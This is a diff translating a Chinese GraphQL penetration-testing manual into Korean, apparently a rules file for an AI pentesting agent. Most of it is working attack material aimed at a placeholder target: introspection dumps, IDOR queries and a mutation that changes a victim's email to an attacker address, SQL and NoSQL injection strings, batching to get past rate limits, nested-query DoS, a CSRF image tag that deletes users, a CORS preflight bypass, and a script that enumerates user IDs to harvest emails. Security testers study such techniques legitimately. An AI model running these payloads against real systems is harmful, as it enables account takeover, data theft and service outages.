@@ -1,17 +1,17 @@
-> 结构：上半原有是主线；下半补充加深。短表没点名时按现场：自省 / 越权 id / 注入 / 批量。不必整篇通读。
+> 구조: 상반부는 원래 주선이고, 하반부는 보충 심화이다. 짧은 표에서 지목하지 않으면 현장 기준으로 자기성찰 / 권한 초과 id / 인젝션 / 배치를 본다. 전체를 통독할 필요는 없다.
 >
-> 写不写只认 `~/.grok/rules/vuln-report-format.md`。Introspection 仅 schema、无敏感字段 → 继续挖字段/越权/注入。
+> 작성 여부는 오직 `~/.grok/rules/vuln-report-format.md`만 따른다. Introspection은 schema만 있고 민감 필드가 없음 → 계속 필드/권한 초과/인젝션을 파야 한다.
 
-## 一、原有知识库
+## 1. 기존 지식 베이스
 
-# GraphQL 安全测试手册
+# GraphQL 보안 테스트 매뉴얼
 
-## 一、GraphQL 识别
+## 1. GraphQL 식별
 
-### 常见端点路径
+### 일반적인 엔드포인트 경로
 
 ```bash
-# 标准路径
+# 표준 경로
 /graphql
 /graphiql
 /v1/graphql
@@ -19,19 +19,19 @@
 /query
 /gql
 
-# 检测方法
+# 검사 방법
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __typename }"}'
 
-# 返回 {"data":{"__typename":"Query"}} → 确认是 GraphQL
+# 반환 {"data":{"__typename":"Query"}} → GraphQL임을 확인
 ```
 
 ---
 
-## 二、Introspection 查询（Schema 泄露）
+## 2. Introspection 쿼리(Schema 유출)
 
-### 完整 Introspection Query
+### 전체 Introspection 쿼리
 
 ```graphql
 query IntrospectionQuery {
@@ -127,43 +127,43 @@ fragment TypeRef on __Type {
 }
 ```
 
-### 简化版 Introspection
+### 간소화된 Introspection
 
 ```bash
-# 获取所有类型
+# 모든 타입 가져오기
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __schema { types { name } } }"}'
 
-# 获取所有查询
+# 모든 쿼리 가져오기
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __schema { queryType { fields { name } } } }"}'
 
-# 获取所有 mutation
+# 모든 mutation 가져오기
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __schema { mutationType { fields { name } } } }"}'
 ```
 
-### 从 Schema 中挖掘信息
+### Schema에서 정보 추출하기
 
 ```
-关注点:
-1. 管理员专用 mutation: deleteUser, updateRole, banUser
-2. 内部字段: isAdmin, internalId, secretToken
-3. 隐藏查询: adminUsers, internalLogs, debugInfo
-4. 敏感类型: CreditCard, BankAccount, PrivateMessage
+주안점:
+1. 관리자 전용 mutation: deleteUser, updateRole, banUser
+2. 내부 필드: isAdmin, internalId, secretToken
+3. 숨겨진 쿼리: adminUsers, internalLogs, debugInfo
+4. 민감한 타입: CreditCard, BankAccount, PrivateMessage
 ```
 
 ---
 
-## 三、越权测试
+## 3. 권한 초과 테스트
 
-### 水平越权
+### 수평적 권한 초과
 
 ```graphql
-# 查询他人信息
+# 다른 사람 정보 조회
 query {
   user(id: "VICTIM_ID") {
     id
@@ -176,7 +176,7 @@ query {
   }
 }
 
-# 修改他人数据（仅验证，不实际执行）
+# 다른 사람 데이터 수정 (검증만, 실제 실행 안 함)
 mutation {
   updateUser(id: "VICTIM_ID", input: {email: "attacker@evil.com"}) {
     id
@@ -185,10 +185,10 @@ mutation {
 }
 ```
 
-### 垂直越权
+### 수직적 권한 상승
 
 ```graphql
-# 普通用户调用管理员 mutation
+# 일반 사용자가 관리자 mutation 호출
 mutation {
   deleteUser(id: "TARGET_ID") {
     success
@@ -207,12 +207,12 @@ mutation {
 
 ---
 
-## 四、注入测试
+## 4. 인젝션 테스트
 
-### SQL 注入
+### SQL 인젝션
 
 ```graphql
-# 在参数中注入 SQL
+# 매개변수에 SQL 주입
 query {
   user(id: "1' OR '1'='1") {
     id
@@ -228,10 +228,10 @@ query {
 }
 ```
 
-### NoSQL 注入
+### NoSQL 인젝션
 
 ```graphql
-# MongoDB 注入
+# MongoDB 주입
 query {
   user(id: "{\"$ne\": null}") {
     id
@@ -242,12 +242,12 @@ query {
 
 ---
 
-## 五、批量查询攻击
+## 5. 배치 쿼리 공격
 
-### Query Batching（绕过速率限制）
+### Query Batching(속도 제한 우회)
 
 ```bash
-# 单次请求发送多个查询
+# 한 번의 요청으로 여러 쿼리 전송
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '[
@@ -259,7 +259,7 @@ curl -X POST "https://target.com/graphql" \
   ]'
 ```
 
-### Alias 批量查询
+### Alias 일괄 조회
 
 ```graphql
 query {
@@ -273,10 +273,10 @@ query {
 
 ---
 
-## 六、嵌套查询 DoS
+## 6. 중첩 쿼리 DoS
 
 ```graphql
-# 深度嵌套消耗服务器资源
+# 깊은 중첩으로 서버 리소스 소모
 query {
   user(id: "1") {
     posts {
@@ -301,7 +301,7 @@ query {
   }
 }
 
-# 循环引用 DoS
+# 순환 참조 DoS
 query {
   user(id: "1") {
     friends {
@@ -321,36 +321,36 @@ query {
 
 ---
 
-## 七、字段建议利用
+## 7. 필드 제안 활용
 
 ```bash
-# 故意拼错字段名，利用 "Did you mean" 错误枚举字段
+# 고의로 필드명을 잘못 입력해 "Did you mean" 오류로 필드 열거
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ user { passwrd } }"}'
 
-# 响应可能包含: "Did you mean: password, passwordHash?"
-# 从而发现隐藏字段
+# 응답에 다음이 포함될 수 있음: "Did you mean: password, passwordHash?"
+# 이를 통해 숨겨진 필드를 발견
 ```
 
 ---
 
-## 八、CSRF 测试
+## 8. CSRF 테스트
 
-### GET 请求 CSRF
+### GET 요청 CSRF
 
 ```bash
-# 部分 GraphQL 端点支持 GET 请求
+# 일부 GraphQL 엔드포인트는 GET 요청을 지원
 curl "https://target.com/graphql?query={user(id:\"1\"){email}}"
 
-# 如果支持 GET → 可构造 CSRF
+# GET을 지원하면 → CSRF를 구성할 수 있음
 <img src="https://target.com/graphql?query=mutation{deleteUser(id:\"1\"){success}}">
 ```
 
-### Content-Type 绕过
+### Content-Type 우회
 
 ```bash
-# 尝试 text/plain 绕过 CORS 预检
+# text/plain으로 CORS 프리플라이트 우회 시도
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: text/plain" \
   -d '{"query": "mutation { deleteUser(id: \"1\") { success } }"}'
@@ -358,71 +358,71 @@ curl -X POST "https://target.com/graphql" \
 
 ---
 
-## 九、信息泄露
+## 9. 정보 유출
 
-### 错误信息泄露
+### 오류 정보 유출
 
 ```graphql
-# 触发错误获取内部信息
+# 오류를 발생시켜 내부 정보 획득
 query {
   user(id: "invalid_id_format_to_trigger_error") {
     id
   }
 }
 
-# 响应可能包含:
-# - 数据库错误（SQL 语句）
-# - 内部路径（/var/www/app/...）
-# - 框架版本
+# 응답에 포함될 수 있음:
+# - 데이터베이스 오류(SQL 문)
+# - 내부 경로(/var/www/app/...)
+# - 프레임워크 버전
 ```
 
-### 调试模式检测
+### 디버그 모드 탐지
 
 ```bash
-# 检查是否开启调试模式
+# 디버그 모드 활성화 여부 확인
 curl -X POST "https://target.com/graphql" \
   -H "Content-Type: application/json" \
   -d '{"query": "{ __schema { directives { name } } }"}'
 
-# 如果返回 @debug, @internal 等指令 → 可能有调试功能
+# @debug, @internal 등의 지시어가 반환되면 → 디버그 기능이 있을 수 있음
 ```
 
 ---
 
-## 十、工具推荐
+## 10. 도구 추천
 
-### graphw00f（指纹识别）
+### graphw00f（지문 인식）
 
 ```bash
-# 识别 GraphQL 引擎类型
+# GraphQL 엔진 유형 식별
 pip3 install graphw00f
 graphw00f -t https://target.com/graphql
 ```
 
-### InQL（Burp 插件）
+### InQL（Burp 플러그인）
 
 ```
-功能:
-- 自动 Introspection
-- 生成查询模板
-- 批量测试
-- 可视化 Schema
+기능:
+- 자동 인트로스펙션
+- 쿼리 템플릿 생성
+- 일괄 테스트
+- 스키마 시각화
 
-安装: Burp → Extender → BApp Store → InQL Scanner
+설치: Burp → Extender → BApp Store → InQL Scanner
 ```
 
-### graphql-voyager（Schema 可视化）
+### graphql-voyager（Schema 시각화）
 
 ```bash
-# 在线工具
+# 온라인 도구
 https://graphql-kit.com/graphql-voyager/
 
-# 本地运行
+# 로컬 실행
 npm install -g graphql-voyager
 voyager --introspection schema.json
 ```
 
-### 自动化测试脚本
+### 자동화 테스트 스크립트
 
 ```python
 import requests
@@ -436,42 +436,42 @@ introspection_query = '{"query": "{ __schema { types { name } } }"}'
 r = requests.post(url, headers=headers, data=introspection_query)
 schema = r.json()
 
-# 提取所有类型
+# 모든 유형 추출
 types = [t['name'] for t in schema['data']['__schema']['types']]
-print(f"发现 {len(types)} 个类型:")
+print(f"발견 {len(types)}개 유형:")
 for t in types:
-    if not t.startswith('__'):  # 过滤内置类型
+    if not t.startswith('__'):  # 내장 유형 필터링
         print(f"  - {t}")
 
-# 批量 ID 枚举
+# 일괄 ID 열거
 for user_id in range(1, 101):
     query = f'{{"query": "{{ user(id: \\"{user_id}\\") {{ id email }} }}"}}'
     r = requests.post(url, headers=headers, data=query)
     if r.status_code == 200 and 'email' in r.text:
-        print(f"用户 {user_id}: {r.json()}")
+        print(f"사용자 {user_id}: {r.json()}")
 ```
 
 ---
 
-## 十一、防护检测
+## 11. 방어 탐지
 
 ```bash
-# 检测是否有查询深度限制
-# 发送深度 20 的嵌套查询，观察是否被拦截
+# 쿼리 깊이 제한 여부 확인
+# 깊이 20의 중첩 쿼리를 전송하여 차단되는지 관찰
 
-# 检测是否有查询复杂度限制
-# 发送包含 100 个字段的查询
+# 쿼리 복잡도 제한 여부 확인
+# 100개 필드를 포함한 쿼리 전송
 
-# 检测是否有速率限制
-# 短时间内发送 100 次相同查询
+# 속도 제한 여부 확인
+# 짧은 시간 내 동일 쿼리 100회 전송
 
-# 检测是否禁用 Introspection
-# 发送 __schema 查询，返回错误 → 已禁用
+# Introspection 비활성화 여부 확인
+# __schema 쿼리 전송, 오류 반환 → 비활성화됨
 ```
 
 ---
 
-## 二、补充：graphql-and-hidden-parameters
+## 2. 보충: graphql-and-hidden-parameters
 
 ### graphql-and-hidden-parameters
 
